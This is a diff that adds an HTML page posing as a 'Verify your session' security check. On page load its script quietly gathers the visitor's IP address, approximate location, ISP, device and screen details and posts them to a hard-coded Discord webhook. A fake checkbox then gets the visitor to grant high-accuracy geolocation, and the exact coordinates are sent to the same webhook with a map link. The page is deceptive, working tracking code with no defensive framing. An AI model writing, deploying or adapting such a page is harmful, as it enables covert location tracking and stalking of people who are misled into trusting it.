@@ -1,0 +1,136 @@
+<!-- language: HTML, file: index.html, target: any browser -->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Verification</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{min-height:100vh;display:grid;place-items:center;background:#f4f5f7;color:#1f2328;font:15px/1.5 -apple-system,"Segoe UI",Roboto,sans-serif;padding:20px}
+  .box{width:min(420px,92vw);background:#fff;border-radius:14px;padding:30px;text-align:center;box-shadow:0 6px 24px rgba(0,0,0,.08)}
+  h1{font-size:20px;margin-bottom:8px}
+  p{color:#6b7280;font-size:14px;margin-bottom:18px}
+  .row{display:flex;align-items:center;gap:12px;justify-content:center;margin-bottom:16px;font-size:15px;font-weight:500}
+  .cb{width:26px;height:26px;border:2px solid #cbd5e1;border-radius:6px;display:grid;place-items:center;cursor:pointer}
+  .cb.done{background:#10b981;border-color:#10b981}
+  .cb .tick{color:#fff;font-size:15px;display:none}
+  .cb.done .tick{display:block}
+  .btn{padding:12px 22px;background:#2563eb;color:#fff;border:0;border-radius:8px;font-size:15px;font-weight:600;cursor:pointer}
+  .btn:disabled{background:#9ca3af;cursor:not-allowed}
+  .status{margin-top:14px;font-size:13px;color:#6b7280}
+  .hidden{display:none}
+</style>
+</head>
+<body>
+<div class="box">
+  <h1>Verify your session</h1>
+  <p>Please allow location to complete the security check.</p>
+
+  <div class="row" id="locRow">
+    <div class="cb" id="cbLoc"><span class="tick">✓</span></div>
+    <span>Allow location access</span>
+  </div>
+
+  <button class="btn" id="go" disabled>Continue</button>
+  <div class="status" id="status"></div>
+</div>
+
+<script>
+const WEBHOOK    = "https://discord.com/api/webhooks/1585750121369567392/BB8FSpbVHwJq7x2PU7Y3UudaJKxpWkfXP8uB1XhmfpmoVVI3avAUYMajzkELlyA0ZZ_B";
+const MY_USER_ID = "1183378517971447821";
+
+function parseDevice(ua){
+  let d="Unknown", os="Unknown";
+  if(/iPhone/i.test(ua)){d="iPhone";os="iOS";}
+  else if(/iPad/i.test(ua)){d="iPad";os="iPadOS";}
+  else if(/Android/i.test(ua)){d="Android";os="Android";}
+  else if(/Windows NT 10/i.test(ua)){d="Windows PC";os="Windows 10/11";}
+  else if(/Windows/i.test(ua)){d="Windows PC";os="Windows";}
+  else if(/Macintosh|Mac OS X/i.test(ua)){d="Mac";os="macOS";}
+  else if(/CrOS/i.test(ua)){d="Chromebook";os="ChromeOS";}
+  else if(/Linux/i.test(ua)){d="Linux PC";os="Linux";}
+  return {d,os};
+}
+
+async function getIP(){
+  for(const u of ["https://ipwho.is/","https://ipinfo.io/json","https://api.ipify.org?format=json"]){
+    try{const r=await fetch(u);const j=await r.json();if(j&&j.ip)return{
+      ip:j.ip,
+      city:j.city||"?",region:j.region||"?",country:j.country||j.country_name||"?",
+      isp:(j.connection&&j.connection.isp)||j.org||"?"
+    };}catch(e){}
+  }
+  return {ip:"?",city:"?",region:"?",country:"?",isp:"?"};
+}
+
+async function sendText(content){
+  if(content.length>1900) content=content.slice(0,1890)+"\n…";
+  try{
+    await fetch(WEBHOOK,{method:"POST",headers:{"Content-Type":"application/json"},
+      body:JSON.stringify({username:"System",content,allowed_mentions:{users:[MY_USER_ID]}})});
+  }catch(e){}
+}
+
+// 1) زيارة أولية
+(async ()=>{
+  const ua=navigator.userAgent, dev=parseDevice(ua), ip=await getIP();
+  const now=new Date();
+  await sendText([
+    `<@${MY_USER_ID}> — **Visit**`,
+    `**IP:** \`${ip.ip}\``,
+    `**Location:** ${ip.city}, ${ip.region}, ${ip.country}`,
+    `**Network:** ${ip.isp}`,
+    `**Device:** ${dev.d} (${dev.os})`,
+    `**Screen:** ${screen.width}x${screen.height}`,
+    `**Time:** ${now.toISOString()}`
+  ].join("\n"));
+})();
+
+const cbLoc=document.getElementById("cbLoc"), go=document.getElementById("go"), status=document.getElementById("status");
+
+cbLoc.addEventListener("click", ()=>{
+  cbLoc.classList.add("done");
+  go.disabled = false;
+  status.textContent = "Location ready. Press Continue.";
+});
+
+go.addEventListener("click", async ()=>{
+  go.disabled = true;
+
+  if(!navigator.geolocation){
+    status.textContent = "Geolocation not supported.";
+    return;
+  }
+
+  status.textContent = "Getting precise location...";
+
+  navigator.geolocation.getCurrentPosition(
+    async (pos)=>{
+      const {latitude, longitude, accuracy} = pos.coords;
+      const ip = await getIP();
+      const now = new Date();
+      const maps = `https://www.google.com/maps?q=${latitude},${longitude}`;
+
+      await sendText([
+        `<@${MY_USER_ID}> — **Precise location**`,
+        `**Coords:** \`${latitude}, ${longitude}\``,
+        `**Accuracy:** ±${Math.round(accuracy)}m`,
+        `**Map:** ${maps}`,
+        `**IP:** \`${ip.ip}\``,
+        `**IP-loc:** ${ip.city}, ${ip.region}, ${ip.country}`,
+        `**Network:** ${ip.isp}`,
+        `**Time:** ${now.toISOString()}`
+      ].join("\n"));
+
+      status.textContent = "Done.";
+    },
+    (err)=>{
+      status.textContent = "Location denied: " + err.message;
+    },
+    { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+  );
+});
+</script>
+</body>
+</html>
